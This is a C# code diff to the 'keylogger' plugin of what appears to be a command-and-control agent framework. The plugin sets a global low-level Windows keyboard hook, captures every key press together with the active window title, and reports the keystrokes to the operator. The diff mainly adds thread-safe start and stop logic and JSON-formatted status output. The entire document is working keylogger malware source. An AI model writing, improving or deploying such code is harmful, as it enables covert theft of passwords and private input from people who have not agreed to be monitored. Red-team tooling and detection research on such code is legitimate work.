@@ -2,12 +2,31 @@
 using System.Diagnostics;
 using System.Runtime.InteropServices;
 using System.Text;
+using System.Text.Json.Serialization;
 using Agent.Interfaces;
 using Agent.Models;
 using Agent.Utilities;
 
 namespace Agent
 {
+    internal sealed class KeyloggerOutput
+    {
+        [JsonPropertyName("action")]
+        public string Action { get; set; } = string.Empty;
+
+        [JsonPropertyName("running")]
+        public bool Running { get; set; }
+
+        [JsonPropertyName("message")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public string? Message { get; set; }
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(KeyloggerOutput))]
+    internal partial class KeyloggerJsonContext : JsonSerializerContext
+    {
+    }
     public class Keystroke
     {
         public Keystroke(IntPtr hWin, int iKey)
@@ -32,13 +51,14 @@ namespace Agent
 
     public class Plugin : IPlugin
     {
+        private const int StopWaitTimeoutMs = 500;
         public string Name => "keylogger";
+        private readonly object _stateLock = new();
         private bool isRunning = false;
+        private Task? workerTask;
         public string task_id = String.Empty;
-        public CancellationTokenSource cts = new CancellationTokenSource();
+        public CancellationTokenSource? cts;
         private ConcurrentQueue<Keystroke> keyQueue = new ConcurrentQueue<Keystroke>();
-        private delegate void KeyboardEvent();
-        private event KeyboardEvent OnKbHappened;
         private IMessageManager messageManager { get; set; }
 
         public Plugin(IMessageManager messageManager, IAgentConfig config, ILogger logger, ITokenManager tokenManager, ISpawner spawner, IPythonManager pythonManager)
@@ -50,56 +70,168 @@ namespace Agent
             Dictionary<string, string> args = Misc.ConvertJsonStringToDict(job.task.parameters);
             if (!args.TryGetValue("action", out var action) || string.IsNullOrWhiteSpace(action))
             {
-                messageManager.WriteLine("Missing required 'action' parameter.", job.task.id, true, "error");
+                messageManager.WriteError(job.task.id, "Missing required 'action' parameter.", "invalid_arguments");
                 return;
             }
 
-            if (action.Equals("stop", StringComparison.OrdinalIgnoreCase))
+            bool isStart = action.Equals("start", StringComparison.OrdinalIgnoreCase);
+            bool isStop = action.Equals("stop", StringComparison.OrdinalIgnoreCase);
+            if (!isStart && !isStop)
+            {
+                messageManager.WriteError(job.task.id, $"Invalid action '{action}'. Expected 'start' or 'stop'.", "invalid_action");
+                return;
+            }
+
+            if (isStop)
+            {
+                bool wasRunning;
+                lock (_stateLock)
+                {
+                    wasRunning = this.isRunning;
+                    if (wasRunning)
+                    {
+                        try
+                        {
+                            this.cts?.Cancel();
+                        }
+                        catch (ObjectDisposedException)
+                        {
+                        }
+                        this.isRunning = false;
+                    }
+                }
+
+                messageManager.WriteJson(
+                    job.task.id,
+                    new KeyloggerOutput
+                    {
+                        Action = "stop",
+                        Running = false,
+                        Message = wasRunning ? "Tasked to stop." : "Task is not running.",
+                    },
+                    KeyloggerJsonContext.Default.KeyloggerOutput);
+                return;
+            }
+
+            Task? pendingTeardown = null;
+            lock (_stateLock)
+            {
+                if (!this.isRunning && this.workerTask is { IsCompleted: false })
+                {
+                    pendingTeardown = this.workerTask;
+                }
+            }
+
+            if (pendingTeardown is not null)
+            {
+                await Task.WhenAny(pendingTeardown, Task.Delay(StopWaitTimeoutMs));
+            }
+
+            CancellationTokenSource? localCts = null;
+            TaskCompletionSource? startGate = null;
+            bool alreadyRunning = false;
+            bool stillStopping = false;
+            lock (_stateLock)
             {
                 if (this.isRunning)
                 {
-                    cts.Cancel();
-                    this.isRunning = false;
-                    messageManager.WriteLine("Tasked to stop.", job.task.id, true);
+                    alreadyRunning = true;
+                }
+                else if (this.workerTask is { IsCompleted: false })
+                {
+                    stillStopping = true;
                 }
                 else
                 {
-                    messageManager.WriteLine("Task is not running.", job.task.id, true);
+                    localCts = CancellationTokenSource.CreateLinkedTokenSource(job.cancellationtokensource.Token);
+                    startGate = new TaskCompletionSource(TaskCreationOptions.RunContinuationsAsynchronously);
+                    this.cts = localCts;
+                    this.isRunning = true;
+                    CancellationToken token = localCts.Token;
+                    string sessionTaskId = job.task.id;
+                    TaskCompletionSource gate = startGate;
+                    this.workerTask = Task.Run(async () =>
+                    {
+                        await gate.Task.ConfigureAwait(false);
+                        StartKeylogger(sessionTaskId, token, localCts);
+                    });
                 }
+            }
+
+            if (alreadyRunning)
+            {
+                messageManager.WriteJson(
+                    job.task.id,
+                    new KeyloggerOutput { Action = "start", Running = true, Message = "Already running." },
+                    KeyloggerJsonContext.Default.KeyloggerOutput);
                 return;
             }
 
-            if (!this.isRunning)
+            if (stillStopping)
             {
-                cts?.Dispose();
-                cts = new CancellationTokenSource();
-                this.isRunning = true;
-                var token = cts.Token;
-                _ = Task.Run(() => StartKeylogger(job.task.id, token));
-                messageManager.WriteLine("Keylogger started.", job.task.id, true);
+                messageManager.WriteError(job.task.id, "Keylogger is still stopping. Please try again shortly.", "stopping");
+                return;
             }
-            else
+
+            try
             {
-                messageManager.WriteLine("Already running", job.task.id, true);
+                messageManager.WriteNdJson(
+                    job.task.id,
+                    new KeyloggerOutput { Action = "start", Running = true, Message = "Keylogger started." },
+                    KeyloggerJsonContext.Default.KeyloggerOutput,
+                    completed: false);
+            }
+            finally
+            {
+                startGate?.TrySetResult();
             }
         }
-        public bool StartKeylogger(string task_id) => StartKeylogger(task_id, cts.Token);
-
-        private bool StartKeylogger(string task_id, CancellationToken cancellationToken)
+        public bool StartKeylogger(string sessionTaskId)
         {
-            this.isRunning = true;
-            this.task_id = task_id;
-            this.OnKbHappened += Kl_OnKbHappened;
+            CancellationToken token;
+            lock (_stateLock)
+            {
+                token = this.cts?.Token ?? CancellationToken.None;
+            }
+
+            return StartKeylogger(sessionTaskId, token, ownedCts: null);
+        }
+
+        private bool StartKeylogger(string sessionTaskId, CancellationToken cancellationToken, CancellationTokenSource? ownedCts)
+        {
+            if (ownedCts is null)
+            {
+                lock (_stateLock)
+                {
+                    this.isRunning = true;
+                }
+            }
+
             IntPtr hook = IntPtr.Zero;
             Native.HookProc? callback = null;
             try
             {
-                callback = CallbackFunction;
+                if (cancellationToken.IsCancellationRequested)
+                {
+                    messageManager.WriteNdJson(
+                        sessionTaskId,
+                        new KeyloggerOutput { Action = "stop", Running = false, Message = "Finished executing." },
+                        KeyloggerJsonContext.Default.KeyloggerOutput,
+                        completed: true);
+                    return true;
+                }
+
+                callback = (code, wParam, lParam) => HandleHookCallback(sessionTaskId, code, wParam, lParam);
                 using var currentProcess = Process.GetCurrentProcess();
                 var module = currentProcess.MainModule?.ModuleName;
                 if (string.IsNullOrEmpty(module))
                 {
-                    messageManager.WriteLine("Failed to resolve main module name.", task_id, true, "error");
+                    messageManager.WriteNdJson(
+                        sessionTaskId,
+                        new ErrorOutput { Error = "Failed to resolve main module name.", Code = "module_resolve_error" },
+                        StructuredOutputJsonContext.Default.ErrorOutput,
+                        completed: true,
+                        status: "error");
                     return false;
                 }
 
@@ -107,7 +239,12 @@ namespace Agent
                 hook = Native.SetWindowsHookEx(Native.HookType.WH_KEYBOARD_LL, callback, moduleHandle, 0);
                 if (hook == IntPtr.Zero)
                 {
-                    messageManager.WriteLine($"Failed to set hook (Win32 error: {Marshal.GetLastWin32Error()}).", task_id, true, "error");
+                    messageManager.WriteNdJson(
+                        sessionTaskId,
+                        new ErrorOutput { Error = $"Failed to set hook (Win32 error: {Marshal.GetLastWin32Error()}).", Code = "hook_error" },
+                        StructuredOutputJsonContext.Default.ErrorOutput,
+                        completed: true,
+                        status: "error");
                     return false;
                 }
 
@@ -119,11 +256,20 @@ namespace Agent
 
                 GC.KeepAlive(callback);
 
-                messageManager.WriteLine("Finished executing.", task_id, true);
+                messageManager.WriteNdJson(
+                    sessionTaskId,
+                    new KeyloggerOutput { Action = "stop", Running = false, Message = "Finished executing." },
+                    KeyloggerJsonContext.Default.KeyloggerOutput,
+                    completed: true);
             }
             catch (Exception ex)
             {
-                messageManager.WriteLine(ex.ToString(), task_id, true, "error");
+                messageManager.WriteNdJson(
+                    sessionTaskId,
+                    new ErrorOutput { Error = ex.ToString(), Code = "keylogger_error" },
+                    StructuredOutputJsonContext.Default.ErrorOutput,
+                    completed: true,
+                    status: "error");
                 return false;
             }
             finally
@@ -133,22 +279,30 @@ namespace Agent
                     Native.UnhookWindowsHookEx(hook);
                 }
                 GC.KeepAlive(callback);
-                this.OnKbHappened -= Kl_OnKbHappened;
-                this.isRunning = false;
+                lock (_stateLock)
+                {
+                    if (ownedCts is null || ReferenceEquals(this.cts, ownedCts))
+                    {
+                        this.isRunning = false;
+                        if (ownedCts is not null)
+                        {
+                            this.cts = null;
+                        }
+                    }
+                    ownedCts?.Dispose();
+                }
             }
 
             return true;
         }
 
-        private void Kl_OnKbHappened()
+        private void FlushKeystroke(string sessionTaskId)
         {
-            Keystroke ks;
-
-            if (this.keyQueue.TryDequeue(out ks)) {
+            if (this.keyQueue.TryDequeue(out Keystroke? ks))
+            {
                 string key = ConvertKeyStroke(ks.keyCode);
-                messageManager.AddKeystroke(ks.GetWindowTitle(), this.task_id, key);
+                messageManager.AddKeystroke(ks.GetWindowTitle(), sessionTaskId, key);
             }
-            return;
         }
 
         private string ConvertKeyStroke(int ks)
@@ -352,7 +506,7 @@ namespace Agent
 
             return key;
         }
-        private IntPtr CallbackFunction(Int32 code, IntPtr wParam, IntPtr lParam)
+        private IntPtr HandleHookCallback(string sessionTaskId, Int32 code, IntPtr wParam, IntPtr lParam)
         {
             if (code >= 0 && (wParam == 0x100 || wParam == 0x104))
             {
@@ -362,7 +516,7 @@ namespace Agent
                     int vKey = Marshal.ReadInt32(lParam);
                     Keystroke ks = new Keystroke(hWindow, vKey);
                     this.keyQueue.Enqueue(ks);
-                    this.OnKbHappened?.Invoke();
+                    FlushKeystroke(sessionTaskId);
                 }
 
             }
